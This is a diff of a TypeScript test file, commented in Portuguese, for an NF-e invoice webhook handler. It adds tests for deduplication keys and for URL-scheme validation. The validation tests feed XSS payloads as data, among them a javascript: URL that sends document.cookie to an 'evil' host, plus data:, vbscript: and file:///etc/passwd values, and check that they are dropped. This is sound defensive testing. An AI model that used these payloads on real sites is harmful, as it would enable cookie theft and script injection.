@@ -138,7 +138,9 @@ describe('extrairIdentificadores', () => {
       event: 'INVOICE_NFE_AUTHORIZED',
       externalReference: 'VENDA-000001',
     });
-    expect(r.eventId).toBe('evt_123');
+    // I-4: a chave sempre compõe tipo + id. O id sozinho voltou a ser o que
+    // ele de fato é — um identificador cujo escopo a spec não documenta.
+    expect(r.eventId).toBe('INVOICE_NFE_AUTHORIZED:evt_123');
     expect(r.eventType).toBe('INVOICE_NFE_AUTHORIZED');
     expect(r.externalReference).toBe('VENDA-000001');
   });
@@ -162,6 +164,79 @@ describe('extrairIdentificadores', () => {
     // Mesmo evento → mesma chave → deduplicação continua funcionando
     expect(a.eventId).toBe(b.eventId);
     expect(a.eventId).toContain('VENDA-000003');
+  });
+
+  // ── I-4: a chave de deduplicação não pode colapsar eventos distintos ──────
+  describe('I-4: composição do eventId', () => {
+    // A asserção que sustenta a correção: a spec não documenta o schema do
+    // payload, então `p.id` pode perfeitamente ser o id da NOTA ou do PEDIDO,
+    // não do evento. Se for, CREATED/AUTHORIZED/ERROR da mesma nota
+    // compartilhavam eventId, o unique (provider, event_id) respondia
+    // "200 (duplicado)" e o AUTHORIZED era descartado em silêncio — a nota
+    // ficava presa em NFE_PROCESSING para sempre.
+    it('eventos de tipos diferentes com o MESMO id não colapsam na mesma chave', () => {
+      const criado = extrairIdentificadores({
+        id: 'nf_777',
+        event: 'INVOICE_NFE_CREATED',
+        externalReference: 'VENDA-000004',
+      });
+      const autorizado = extrairIdentificadores({
+        id: 'nf_777',
+        event: 'INVOICE_NFE_AUTHORIZED',
+        externalReference: 'VENDA-000004',
+      });
+      const erro = extrairIdentificadores({
+        id: 'nf_777',
+        event: 'INVOICE_NFE_ERROR',
+        externalReference: 'VENDA-000004',
+      });
+
+      expect(new Set([criado.eventId, autorizado.eventId, erro.eventId]).size).toBe(3);
+    });
+
+    it('a reentrega do MESMO evento continua gerando a mesma chave (dedup legítima preservada)', () => {
+      const payload = {
+        id: 'evt_555',
+        event: 'INVOICE_NFE_AUTHORIZED',
+        externalReference: 'VENDA-000005',
+      };
+
+      expect(extrairIdentificadores(payload).eventId).toBe(
+        extrairIdentificadores({ ...payload }).eventId,
+      );
+    });
+
+    // Segundo vetor do I-4, no fallback: rejeição → reemissão → nova
+    // rejeição são DOIS eventos distintos, do mesmo tipo, para a mesma
+    // venda. Com a chave derivada só de tipo+referência, a segunda rejeição
+    // era descartada como duplicada e o operador ficava com a mensagem
+    // errada na tela.
+    it('sem id no payload, dois eventos distintos do mesmo tipo para a mesma venda geram chaves diferentes', () => {
+      const primeiraRejeicao = extrairIdentificadores({
+        event: 'INVOICE_NFE_ERROR',
+        externalReference: 'VENDA-000006',
+        error: { code: '539', message: 'Duplicidade de NF-e' },
+      });
+      const segundaRejeicao = extrairIdentificadores({
+        event: 'INVOICE_NFE_ERROR',
+        externalReference: 'VENDA-000006',
+        error: { code: '225', message: 'Falha no schema do XML' },
+      });
+
+      expect(primeiraRejeicao.eventId).not.toBe(segundaRejeicao.eventId);
+    });
+
+    it('sem id no payload, a reentrega byte a byte idêntica continua deduplicando', () => {
+      const payload = {
+        event: 'INVOICE_NFE_ERROR',
+        externalReference: 'VENDA-000007',
+        error: { code: '539', message: 'Duplicidade de NF-e' },
+      };
+
+      expect(extrairIdentificadores(payload).eventId).toBe(
+        extrairIdentificadores(JSON.parse(JSON.stringify(payload))).eventId,
+      );
+    });
   });
 
   it('não quebra com payload vazio', () => {
@@ -223,6 +298,60 @@ describe('processarEventoFiscal', () => {
     expect(webhookEventoUpdateMock).toHaveBeenCalledTimes(1);
     expect(webhookEventoUpdateMock.mock.calls[0][0].processedAt).toBeInstanceOf(
       Date,
+    );
+
+    // As URLs https do payload legítimo continuam passando.
+    expect(patch.xmlUrl).toBe('https://base.erp/xml/123');
+    expect(patch.danfeUrl).toBe('https://base.erp/danfe/123');
+  });
+
+  // ── I-3: URL do webhook não pode virar href sem validação de esquema ──────
+  describe('I-3: esquema das URLs de XML/DANFE', () => {
+    function eventoComUrls(xmlUrl: unknown, danfeUrl: unknown) {
+      return [
+        {
+          ...EVENTO_AUTORIZADO,
+          payload: {
+            ...EVENTO_AUTORIZADO.payload,
+            invoice: {
+              ...EVENTO_AUTORIZADO.payload.invoice,
+              xmlUrl,
+              danfeUrl,
+            },
+          },
+        },
+      ];
+    }
+
+    // A asserção que sustenta a correção: o valor NÃO chega ao patch.
+    // Verificar só que "a nota foi atualizada" passaria com o bug intacto.
+    it('descarta javascript: em xmlUrl e danfeUrl em vez de persistir', async () => {
+      webhookEventoSelectMock.mockResolvedValue(
+        eventoComUrls(
+          'javascript:fetch("https://evil/"+document.cookie)',
+          'javascript:alert(1)',
+        ),
+      );
+
+      await processarEventoFiscal('evt-db-1');
+
+      const patch = notaUpdateMock.mock.calls[0][0];
+      expect(patch.status).toBe('NFE_AUTHORIZED');
+      expect(patch.xmlUrl).toBeNull();
+      expect(patch.danfeUrl).toBeNull();
+    });
+
+    it.each(['data:text/html,<script>alert(1)</script>', 'vbscript:msgbox', '/xml/123', 'file:///etc/passwd'])(
+      'descarta %s',
+      async (valor) => {
+        webhookEventoSelectMock.mockResolvedValue(eventoComUrls(valor, valor));
+
+        await processarEventoFiscal('evt-db-1');
+
+        const patch = notaUpdateMock.mock.calls[0][0];
+        expect(patch.xmlUrl).toBeNull();
+        expect(patch.danfeUrl).toBeNull();
+      },
     );
   });
 
